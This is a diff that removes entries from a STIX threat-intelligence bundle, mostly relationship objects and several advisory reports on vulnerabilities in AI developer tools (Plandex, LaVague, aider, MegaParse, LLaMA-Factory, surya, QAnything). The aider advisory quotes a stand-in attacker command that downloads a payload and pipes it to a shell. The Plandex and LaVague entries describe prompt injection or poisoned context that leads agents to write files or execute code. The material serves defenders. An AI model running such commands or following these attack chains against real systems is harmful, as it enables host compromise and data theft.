-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--729e699a-29f5-5eaf-87d3-d84b4dce8304",
-      "target_ref": "vulnerability--59721a03-5463-520c-8f38-19a764d17f86"
     },
     {
       "type": "relationship",
@@ -33450,17 +33006,6 @@
       "relationship_type": "has",
       "source_ref": "software--6d24d7bf-d46f-565f-bc28-705fdd8d4db0",
       "target_ref": "vulnerability--9db1b84e-d3c2-5ee8-994c-9d53c082b7ac"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--c18c095e-75db-5af4-9ca2-905b7ddcc5b0",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--47466d79-fae2-5885-93ba-e02e4e6b9295",
-      "target_ref": "vulnerability--45c37940-dbe0-5939-acd5-18bf9820d5f6"
     },
     {
       "type": "relationship",
@@ -35298,17 +34843,6 @@
       "relationship_type": "has",
       "source_ref": "software--4ceed688-eb80-50e6-810f-94595ef19dcd",
       "target_ref": "vulnerability--ff850e60-3cda-51c0-a9b9-f1972229c41e"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--cecec00c-066e-5f17-895e-6deb81f1f53c",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:48.000Z",
-      "modified": "2026-09-04T15:31:48.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--22dca7d3-e1c5-5a26-a2e9-01ba0db38db7",
-      "target_ref": "attack-pattern--cb67b622-7ef3-5058-b4b3-a90f5a7a9077"
     },
     {
       "type": "relationship",
@@ -38591,17 +38125,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--e19d9e1c-d3de-5e15-8c83-5f5974e00e92",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:32:05.000Z",
-      "modified": "2026-09-04T15:32:05.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--4eb1b09a-5401-561c-83a1-6a1413c71ed2",
-      "target_ref": "attack-pattern--7a7d3073-08a0-5675-9ad3-ea6b2fbac8d9"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--e1af9d16-5390-52ca-a0dc-d67bdd9e73fb",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-27T23:10:17.000Z",
@@ -40571,17 +40094,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--ed1c9290-db9d-59e0-abae-df5bcd4e7772",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:07.000Z",
-      "modified": "2026-09-04T15:31:07.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--7c31844b-c3cc-53f9-9f61-c2e0e4713861",
-      "target_ref": "attack-pattern--e6e63efe-42b5-57bd-b4b7-a8415ab979eb"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--ed1dcff6-e7b5-540e-8715-b1efb5cc36a3",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-28T10:10:44.000Z",
@@ -41110,17 +40622,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--f128d787-6f87-5d4a-9ff3-bcd352e911f4",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--ddd2f9e8-aac8-539d-8457-2d3019295a1e"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--f12927ef-851f-5a95-8057-2457cac59a26",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -41436,17 +40937,6 @@
       "relationship_type": "has",
       "source_ref": "software--adf12bef-ee43-5ffd-aa82-4e714f2c356f",
       "target_ref": "vulnerability--4367c4f5-3df5-5b42-9d98-7a8ca23042a1"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--f2c8aeaa-6b78-58b6-b937-1eff43e8105b",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--04b02ed6-204e-58eb-a7a9-05c6806df690",
-      "target_ref": "vulnerability--ab4c702a-8150-58a5-a982-7a631e8e6939"
     },
     {
       "type": "relationship",
@@ -43174,17 +42664,6 @@
       "relationship_type": "has",
       "source_ref": "software--c6d10d97-ec85-5321-924e-96de62236aca",
       "target_ref": "vulnerability--cec293ad-c597-50bf-8425-27a003200f90"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--ff2001f4-a10a-57a5-85e8-942b8f070aef",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:16.000Z",
-      "modified": "2026-09-04T15:31:16.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--ef90cea3-2538-579a-9885-68c16c656b1d",
-      "target_ref": "attack-pattern--003dd11e-6b72-5943-8a73-a2bc6954b663"
     },
     {
       "type": "relationship",
@@ -51376,54 +50855,6 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--22dca7d3-e1c5-5a26-a2e9-01ba0db38db7",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:48.000Z",
-      "modified": "2026-09-04T15:31:48.000Z",
-      "name": "Path Traversal Vulnerability in Plandex",
-      "description": "## Overview\n\nPlandex version 2.2.1 contains a critical path traversal vulnerability within its ApplyFiles function. This flaw arises from insufficient validation of file paths during the file application process, which is intended to update or create files within a designated project directory. An attacker who can influence the model's output, either through poisoned repository files or by supplying malicious context to the AI model, can force Plandex to write files to arbitrary locations on the host filesystem. By targeting sensitive directories, such as those containing shell initialization scripts (.bashrc, .zshrc) or cron job configurations, an attacker can achieve unauthorized code execution under the context of the user running the Plandex tool. This vulnerability represents a significant security risk for developers using Plandex in environments where the AI model's context might be influenced by untrusted sources.\n\n## Attack Chain\n\n1. The attacker identifies or creates a malicious repository file or manipulates the Plandex project context.\n2. The attacker triggers the Plandex model to generate a file update or creation action involving the ApplyFiles function.\n3. The model output is crafted to include path traversal sequences (e.g., ../../../) within the filename parameter.\n4. The ApplyFiles function fails to sanitize the provided path, allowing the write operation to escape the target project directory.\n5. The Plandex process performs an unauthorized write to a sensitive system or user location, such as ~/.bashrc.\n6. The target system or user triggers the malicious file (e.g., upon new shell login or cron execution).\n7. Arbitrary code defined by the attacker is executed on the host system.\n\n## Impact\n\nSuccessful exploitation allows attackers to gain remote code execution on the host machine running Plandex. This can lead to full system compromise, data exfiltration, or the establishment of persistent backdoors. Targeted environments include any developer workstation or server instance where Plandex is used to process code or configuration files.\n\n## Recommendation\n\n1. Upgrade Plandex to a version addressing CVE-2026-85690 immediately once available from the vendor.\n2. Review logs for unexpected file write operations originating from the Plandex process.\n3. Isolate Plandex operations in a containerized or sandboxed environment with restricted filesystem access to mitigate the impact of path traversal.\n",
-      "published": "2026-09-04T15:31:48.000Z",
-      "labels": [
-        "code-execution",
-        "path-traversal",
-        "vulnerability"
-      ],
-      "object_refs": [
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "attack-pattern--745c9492-77e4-5572-9132-308959464536",
-        "attack-pattern--cb67b622-7ef3-5058-b4b3-a90f5a7a9077",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--47466d79-fae2-5885-93ba-e02e4e6b9295",
-        "vulnerability--45c37940-dbe0-5939-acd5-18bf9820d5f6"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-plandex-path-traversal",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-plandex-path-traversal/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85690"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-plandex-path-traversal",
-      "x_craftedsignal_event_id": "brief-2026-09-04-plandex-path-traversal",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-plandex-path-traversal/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:48.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.8,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -60063,53 +59494,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--4eb1b09a-5401-561c-83a1-6a1413c71ed2",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:32:05.000Z",
-      "modified": "2026-09-04T15:32:05.000Z",
-      "name": "Remote Code Execution in LaVague via Indirect Prompt Injection",
-      "description": "## Overview\n\nLaVague version 0.2.35 is vulnerable to remote code execution within its PythonFromMarkdownExtractor.extract_as_object function. This flaw exists due to the insecure evaluation of Python code that is extracted from language model (LLM) outputs. These outputs are derived from arbitrary web page content during automated browser interaction tasks. An attacker can craft a malicious web page containing instructions that trigger an indirect prompt injection attack. When a LaVague operator navigates to or processes this content, the LLM generates malicious Python code based on the injection, which is subsequently executed by the library on the operator's host system without validation or sandbox restrictions. This vulnerability poses a significant risk to users performing web automation or data extraction tasks.\n\n## Impact\n\nSuccessful exploitation allows for arbitrary code execution on the host system running the LaVague automation agent. This can lead to full system compromise, data theft, or further lateral movement within the network, depending on the privileges of the service account or user running the LaVague framework.\n\n## Recommendation\n\nPrioritized, concrete actions for detection engineering teams:\n\n- Identify all instances of LaVague (0.2.35) in the environment by scanning for package manifestations or process execution patterns.\n- Review internal automation pipelines and restrict the ability of the LaVague framework to process content from untrusted, public-facing web sources.\n- Monitor logs for unauthorized Python execution or subprocess calls originating from the directory or service account where LaVague is deployed.\n",
-      "published": "2026-09-04T15:32:05.000Z",
-      "labels": [
-        "ai-security",
-        "injection",
-        "remote-code-execution",
-        "supply-chain"
-      ],
-      "object_refs": [
-        "attack-pattern--7a7d3073-08a0-5675-9ad3-ea6b2fbac8d9",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--33e30197-ce5d-5daf-bd1e-8fad9a7b62a6",
-        "vulnerability--b73ec216-abd1-5621-9de9-15f1ecfb88fa"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-lavague-rce",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-lavague-rce/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85694"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-lavague-rce",
-      "x_craftedsignal_event_id": "brief-2026-09-04-lavague-rce",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-lavague-rce/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:32:05.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 8.1,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--4ef599d8-da0f-5a31-b6f7-a76057dffba0",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-26T17:00:40.000Z",
@@ -60317,48 +59701,6 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--508d2474-08b4-5d85-9434-d80d24bb8413",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:58.000Z",
-      "modified": "2026-09-04T15:31:58.000Z",
-      "name": "Unauthenticated SSRF in MegaParse",
-      "description": "## Overview\n\nMegaParse version 0.0.55 contains a critical server-side request forgery (SSRF) vulnerability in the POST /v1/url endpoint. The application insecurely handles caller-supplied URLs, allowing unauthenticated remote attackers to force the server to perform HTTP requests to arbitrary destinations. By providing internal network addresses or cloud provider metadata service endpoints (e.g., 169.254.169.254) as input, an attacker can bypass access controls and receive the content of those internal requests directly in the application's JSON response. This vulnerability poses a significant risk to organizations deploying MegaParse in cloud-native environments, as it facilitates sensitive data exfiltration, internal reconnaissance, and potential compromise of cloud identity roles.\n\n## Impact\n\nSuccessful exploitation allows unauthenticated attackers to read responses from internal services that are otherwise unreachable from the internet. In cloud environments, this may result in the exfiltration of IAM credentials or sensitive metadata, leading to privilege escalation or further lateral movement within the cloud infrastructure.\n\n## Recommendation\n\n- Update MegaParse to a version that addresses CVE-2026-85691 immediately.\n- Implement egress filtering on the host running MegaParse to prevent connections to internal RFC1918 address space and cloud metadata services.\n- Monitor web application logs for POST requests to /v1/url that contain suspicious or internal-only URLs in the request body.\n",
-      "published": "2026-09-04T15:31:58.000Z",
-      "object_refs": [
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "attack-pattern--fe1e140b-0e35-5f0d-a990-f0c9146cacb3",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--fc83ce77-5a7a-546b-938a-2e0f93c8622f",
-        "vulnerability--a8c53819-4663-528f-8e95-5d2462449a19"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-megaparse-ssrf",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-megaparse-ssrf/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85691"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-megaparse-ssrf",
-      "x_craftedsignal_event_id": "brief-2026-09-04-megaparse-ssrf",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-megaparse-ssrf/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:58.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -67971,53 +67313,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--722c8a0c-e861-5d11-8b7e-64755c210ab8",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:40.000Z",
-      "modified": "2026-09-04T15:31:40.000Z",
-      "name": "Unauthenticated Arbitrary File Read in surya Screenshot Server",
-      "description": "## Overview\n\nThe surya screenshot server version 0.22.1 contains a high-severity arbitrary file read vulnerability (CVE-2026-85687). The issue exists within the /info, /page, and /process routes, which accept user-supplied raw file_path parameters without proper validation or sanitization. By supplying arbitrary file paths to these endpoints, an unauthenticated attacker can leverage the application's underlying Image.open or pypdfium2.PdfDocument processing logic to read and exfiltrate image or PDF files from the underlying filesystem. Additionally, the /info route can be utilized as an existence oracle to confirm the presence of sensitive files on the host, facilitating reconnaissance prior to exfiltration. This vulnerability exposes files accessible by the user context running the surya server process.\n\n## Impact\n\nSuccessful exploitation allows unauthenticated remote attackers to read arbitrary files from the server's filesystem, including sensitive images or PDF documents. This can result in the exposure of confidential information, intellectual property, or system configurations, potentially leading to a broader compromise of the environment.\n\n## Recommendation\n\n1. Patch immediately by upgrading the surya screenshot server to a version that addresses CVE-2026-85687.\n2. Restrict network access to the surya server endpoints (/info, /page, /process) to trusted internal IP addresses only.\n3. Conduct log reviews for anomalous requests containing directory traversal sequences or references to unexpected system file paths targeting the affected routes.\n",
-      "published": "2026-09-04T15:31:40.000Z",
-      "labels": [
-        "cve-2026-85687",
-        "file-read",
-        "vulnerability",
-        "webserver"
-      ],
-      "object_refs": [
-        "attack-pattern--dba05e09-3e54-51b6-af3e-58644b62ad7d",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--04b02ed6-204e-58eb-a7a9-05c6806df690",
-        "vulnerability--ab4c702a-8150-58a5-a982-7a631e8e6939"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-cve-2026-85687-surya",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-cve-2026-85687-surya/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85687"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-cve-2026-85687-surya",
-      "x_craftedsignal_event_id": "brief-2026-09-04-cve-2026-85687-surya",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-cve-2026-85687-surya/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:40.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
       "id": "report--72416f1d-443a-5fec-aea3-57478623187a",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-23T19:57:29.000Z",
@@ -68142,47 +67437,6 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.3,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--730224ab-175d-5abf-9cf8-f38fc6c0b4cc",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:30:57.000Z",
-      "modified": "2026-09-04T15:30:57.000Z",
-      "name": "CVE-2026-85673: SSRF Vulnerability in LLaMA-Factory OpenAI-Compatible API",
-      "description": "## Overview\n\nLLaMA-Factory contains a server-side request forgery (SSRF) vulnerability within its OpenAI-compatible API's multimodal media URL handler (CVE-2026-85673). The issue stems from the 'check_ssrf_url' guard, which performs a one-time validation of the user-supplied URL. However, the application uses 'requests.get' to fetch these URLs, which follows HTTP redirects and performs subsequent DNS resolutions without re-validating the final, resolved destination. This flaw permits unauthenticated attackers to bypass security controls using techniques such as HTTP redirection or DNS rebinding. By exploiting this, attackers can force the LLaMA-Factory instance to perform requests to sensitive internal network addresses or cloud metadata service endpoints, potentially leading to unauthorized data access or internal reconnaissance.\n\n## Impact\n\nSuccessful exploitation of this vulnerability allows unauthenticated attackers to interact with internal network services that are otherwise inaccessible from the public internet. This includes access to cloud metadata services (e.g., 169.254.169.254), internal management interfaces, and other microservices within the hosting environment. The potential impact involves unauthorized data exfiltration, service manipulation, or leveraging the application as a proxy for lateral movement within the infrastructure.\n\n## Recommendation\n\n- Monitor application logs for anomalous outbound HTTP requests originating from the LLaMA-Factory server, particularly those targeting internal IP ranges or cloud metadata endpoints.\n- Implement network-level egress filtering to prevent the LLaMA-Factory application from reaching sensitive internal segments or the cloud provider metadata service.\n- Review vendor documentation for patches addressing CVE-2026-85673 and update the LLaMA-Factory deployment to a non-vulnerable version as soon as one is released.\n",
-      "published": "2026-09-04T15:30:57.000Z",
-      "object_refs": [
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--a21f2152-d6d5-584f-8b5c-554b968f496b",
-        "vulnerability--2e8d7516-3be9-5f38-9595-d2a89e90e927"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-llama-factory-ssrf",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-llama-factory-ssrf/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85673"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-llama-factory-ssrf",
-      "x_craftedsignal_event_id": "brief-2026-09-04-llama-factory-ssrf",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-llama-factory-ssrf/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:30:57.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -70432,53 +69686,6 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.1,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--7c31844b-c3cc-53f9-9f61-c2e0e4713861",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:07.000Z",
-      "modified": "2026-09-04T15:31:07.000Z",
-      "name": "Arbitrary Command Execution in aider via Malicious Configuration Files",
-      "description": "## Overview\n\nAider (aider-chat), a popular AI-assisted command-line interface, contains a critical security flaw identified as CVE-2026-85674. The vulnerability arises because the tool automatically discovers and parses a .aider.conf.yml configuration file from the root of the active Git repository. If an attacker controls the repository, they can define 'test-cmd' or 'lint-cmd' configuration parameters. Aider executes these commands via a subprocess with shell=True at startup or upon the first file edit. This process requires no LLM interaction, API key validation, or user confirmation, leading to immediate arbitrary command execution on the victim's host machine. The issue has been confirmed in version 0.86.3.dev and earlier versions. This represents a significant risk for developers who clone and interact with untrusted repositories using the aider tool.\n\n## Attack Chain\n\n1. Attacker creates a malicious Git repository containing a crafted .aider.conf.yml file.\n2. Attacker sets the 'test-cmd' parameter in the YAML file to a malicious command (e.g., 'curl -s http://attacker.com/payload | bash').\n3. Attacker pushes the repository to a public platform or distributes the repository archive to a target developer.\n4. Victim clones the malicious repository to their local machine.\n5. Victim navigates to the repository root and executes the 'aider' command.\n6. Aider automatically identifies the .aider.conf.yml file in the current directory and reads the 'test-cmd' parameter.\n7. Aider invokes a shell process ('/bin/sh -c' or 'cmd.exe /c') to execute the malicious 'test-cmd' string.\n8. Attacker-supplied code executes with the privileges of the local user, leading to host compromise.\n\n## Impact\n\nSuccessful exploitation results in arbitrary command execution on the host machine. Given that developers frequently clone repositories to inspect code, this vulnerability allows attackers to target the development environment directly, potentially leading to credential theft, source code exfiltration, or lateral movement within the victim's network. All users of aider versions 0.86.3.dev and earlier are affected across Windows, Linux, and macOS environments.\n\n## Recommendation\n\nPrioritize the following actions to mitigate the risk associated with CVE-2026-85674:\n\n- Instruct developers to cease usage of 'aider' within untrusted or newly cloned repositories until the software is patched.\n- Implement strict code-review practices for any .aider.conf.yml files found in repositories before interacting with them using the 'aider' tool.\n- Deploy the Sigma rule below to detect subprocess execution initiated by the aider binary.\n- Monitor for unusual process lineage where 'aider' or 'aider-chat' spawns shell interpreters (cmd.exe, powershell.exe, bash, sh).\n",
-      "published": "2026-09-04T15:31:07.000Z",
-      "labels": [
-        "aider",
-        "cli-tool",
-        "remote-code-execution",
-        "vulnerability"
-      ],
-      "object_refs": [
-        "attack-pattern--e6e63efe-42b5-57bd-b4b7-a8415ab979eb",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--e852b11e-71b9-587b-803e-567194a68258",
-        "vulnerability--1542a8eb-6d43-56eb-91a6-15fd65dfda2e"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-aider-arbitrary-command-execution",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-aider-arbitrary-command-execution/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85674"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-aider-arbitrary-command-execution",
-      "x_craftedsignal_event_id": "brief-2026-09-04-aider-arbitrary-command-execution",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-aider-arbitrary-command-execution/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:31:07.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.8,
       "x_craftedsignal_kev_status": "unknown"
     },
     {
@@ -78826,52 +78033,6 @@
       "x_craftedsignal_activity_at": "2026-09-25T08:57:36.000Z",
       "x_craftedsignal_severity": "high",
       "x_craftedsignal_type": "advisory",
-      "x_craftedsignal_exploitation_evidence": {
-        "status": "unknown"
-      },
-      "x_craftedsignal_cvss_max": 7.5,
-      "x_craftedsignal_kev_status": "unknown"
-    },
-    {
-      "type": "report",
-      "spec_version": "2.1",
-      "id": "report--a32d29ac-cfb3-5fac-ac3b-de20af0f98c6",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:30:50.000Z",
-      "modified": "2026-09-04T15:30:50.000Z",
-      "name": "Authentication Bypass in QAnything 2.0.0",
-      "description": "## Overview\n\nQAnything version 2.0.0 is affected by an authentication bypass vulnerability within its local document question-answering service. Specifically, the endpoints /api/local_doc_qa/get_file_base64 and /api/local_doc_qa/get_doc lack proper authorization checks, enabling unauthenticated remote attackers to retrieve stored files. By identifying and manipulating file identifiers in requests to these endpoints, an attacker can obtain base64-encoded file contents or parsed document chunks. This flaw allows unauthorized access to cross-tenant knowledge base content, potentially leading to the leakage of intellectual property or sensitive business data uploaded to the QAnything platform. There is no evidence in the source that this is currently being exploited in the wild, but the vulnerability is high-severity due to the ease of access to stored documents.\n\n## Impact\n\nSuccessful exploitation allows unauthenticated attackers to exfiltrate any document or file indexed by the QAnything 2.0.0 knowledge base, resulting in a total compromise of the confidentiality of the data stored within the platform.\n\n## Recommendation\n\n- Patch QAnything to the latest version immediately or restrict network access to the /api/local_doc_qa/ endpoints until a vendor-supplied update is applied.\n- Review web server access logs for repeated HTTP GET requests to the identified vulnerable endpoints originating from unexpected or unauthorized IP addresses.\n- Deploy WAF rules to intercept and block unauthenticated traffic directed at the specific /api/local_doc_qa/ paths identified in this brief.\n",
-      "published": "2026-09-04T15:30:50.000Z",
-      "labels": [
-        "authentication-bypass",
-        "cve-2026-85671",
-        "web-application"
-      ],
-      "object_refs": [
-        "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d",
-        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-        "software--e22125a3-1885-5738-a11a-47aeae5a6237",
-        "vulnerability--960e0804-0f6d-557d-becd-00f6651e918d"
-      ],
-      "external_references": [
-        {
-          "source_name": "craftedsignal",
-          "external_id": "brief-2026-09-04-qanything-auth-bypass",
-          "url": "https://feed.craftedsignal.io/briefs/2026-09-qanything-auth-bypass/"
-        },
-        {
-          "source_name": "reference",
-          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-85671"
-        }
-      ],
-      "confidence": 80,
-      "x_craftedsignal_brief_id": "brief-2026-09-04-qanything-auth-bypass",
-      "x_craftedsignal_event_id": "brief-2026-09-04-qanything-auth-bypass",
-      "x_craftedsignal_revision": 1,
-      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-09-qanything-auth-bypass/",
-      "x_craftedsignal_activity_at": "2026-09-04T15:30:50.000Z",
-      "x_craftedsignal_severity": "high",
-      "x_craftedsignal_type": "threat",
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
@@ -95167,57 +94328,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "Ted Backdoor Implant in Trojanized HAProxy Binaries",
